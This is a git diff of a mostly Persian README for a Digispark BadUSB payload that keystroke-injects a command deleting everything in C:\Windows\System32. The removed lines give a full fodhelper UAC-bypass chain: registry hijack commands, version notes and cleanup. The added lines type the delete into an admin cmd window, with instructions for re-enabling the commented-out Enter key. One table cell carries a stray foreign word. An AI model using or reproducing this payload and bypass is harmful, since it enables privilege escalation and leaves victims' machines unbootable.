@@ -1,63 +1,65 @@
 # DeleteSystem32_AnyLanguage.ino
 
 > ⛔ **DESTRUCTIVE — EDUCATIONAL USE ONLY. TEST ON A VM.**
-> Deletes files in `C:\Windows\System32` **without any UAC prompt** via fodhelper bypass.
-> Works on **any** keyboard language via Alt+Numpad ASCII codes.
-> Windows will not boot afterwards.
+> Types a System32 delete command inside an **admin CMD** window — works on **any** keyboard language.
+> Windows will not boot if the command is executed.
 
-پی‌لود دیجی‌اسپارک که با **بدون هیچ تأیید UAC** فایل‌های `System32` را پاک می‌کند — مستقل از زبان کیبورد، با **fodhelper bypass**.
+پی‌لود دیجی‌اسپارک که دستور پاک‌سازی `System32` را داخل یک پنجره‌ی **cmd با دسترسی ادمین** تایپ می‌کند — **مستقل از زبان کیبورد**.
 
 ---
 
 ## 🎯 کاری که انجام می‌دهد
 
-از ۴ دستور در Run dialog (`Win+R`) استفاده می‌کند — همه با **Alt+Numpad ASCII codes** تایپ می‌شوند:
-
-### مرحله ۱ — Hijack پروتکل ms-settings
-```cmd
-REG ADD "HKCU\SOFTWARE\CLASSES\MS-SETTINGS\SHELL\OPEN\COMMAND" /VE /D "CMD /C DEL /F /S /Q /A C:\WINDOWS\SYSTEM32\*.*" /F
-```
-
-### مرحله ۲ — DelegateExecute خالی
-```cmd
-REG ADD "HKCU\SOFTWARE\CLASSES\MS-SETTINGS\SHELL\OPEN\COMMAND" /V DELEGATEEXECUTE /D "" /F
-```
-
-### مرحله ۳ — اجرای fodhelper → بدون UAC
-```cmd
-FODHELPER.EXE
-```
-`fodhelper.exe` auto-elevate است؛ چون `ms-settings` را hijack کرده‌ایم، payload را با دسترسی ادمین اجرا می‌کند — **بدون پنجره‌ی UAC**.
-
-### مرحله ۴ — Cleanup
-بعد از ۸ ثانیه کلید `HKCU\SOFTWARE\CLASSES\MS-SETTINGS` پاک می‌شود.
+1. `Win + R` → باز شدن Run
+2. تایپ `CMD` با **Alt+Numpad ASCII codes** (مستقل از زبان)
+3. `Ctrl + Shift + Enter` → cmd با دسترسی ادمین
+4. UAC → ⚠️ باید دستی تأیید شود
+5. تایپ دستور: `DEL /F /S /Q /A C:\WINDOWS\SYSTEM32\*.*`
+6. ⛔ **Enter کامنت شده** — برای اجرای واقعی باید uncomment شود
 
 ---
 
 ## 🌍 چرا «AnyLanguage»؟
 
-همه‌ی کاراکترها (شامل `"`، `\`، `*`، `/`) با Alt Code روی Numpad تایپ می‌شوند — مستقل از زبان کیبورد.
+همه‌ی کاراکترها با Alt Code روی Numpad تایپ می‌شوند — مستقل از زبان کیبورد (فارسی، عربی، آلمانی و...).
 
 > ⚠️ **NumLock باید روشن باشد.**
-> ⏱️ تایپ ~۱۴۰ کاراکتر طول می‌کشد (~۲۰ ثانیه برای هر دستور Run) — صبر کن تمام شود.
+> ⏱️ تایپ ~۳۵ کاراکتر چند ثانیه طول می‌کشد.
 
 ---
 
-## ⚠️ محدودیت‌های bypass
+## 🛡️ وضعیت اجرا (SAFE MODE)
 
-- ممکن است روی **آخرین بیلدهای Windows 11** پچ شده باشد
-- روی Windows 10 و اکثر Win11 کار می‌کند
-- نیاز به کاربر لاگین‌شده دارد
-
----
-
-## 🛡️ غیرفعال کردن اجرا
-
-برای تست بدون اجرای payload، خط مرحله‌ی ۳ را کامنت کن:
+این نسخه در حالت **ایمن** کامیت شده — دستور تایپ می‌شود ولی **اجرا نمی‌شود**:
 
 ```cpp
-// runDlg("FODHELPER.EXE");   // ⛔ uncomment ONLY to execute payload
+typeAsciiString("DEL /F /S /Q /A C:\\WINDOWS\\SYSTEM32\\*.*");
+DigiKeyboard.delay(500);
+
+// ⛔ TO EXECUTE: uncomment the line below (this Enter runs the command!)
+// DigiKeyboard.sendKeyStroke(KEY_ENTER);
 ```
+
+### برای فعال‌سازی واقعی
+
+کامنت `//` بالای `sendKeyStroke(KEY_ENTER)` را بردار و دوباره فلش کن.
+همچنین باید روی پنجره‌ی **UAC** هم Yes بزنی.
+
+---
+
+## 📖 توضیح دستور
+
+```
+DEL /F /S /Q /A C:\WINDOWS\SYSTEM32\*.*
+```
+
+| سوئیچ | کار |
+|-------|------|
+| `/F` | حذف فایل‌های read-only |
+| `/S` | حذف در همه‌ی زیرپوشه‌ها |
+| `/Q` | بدون hỏi |
+| `/A` | همه‌ی اتریبیوت‌ها (hidden/system هم) |
+| `*.*` | همه‌ی فایل‌ها |
 
 ---
 
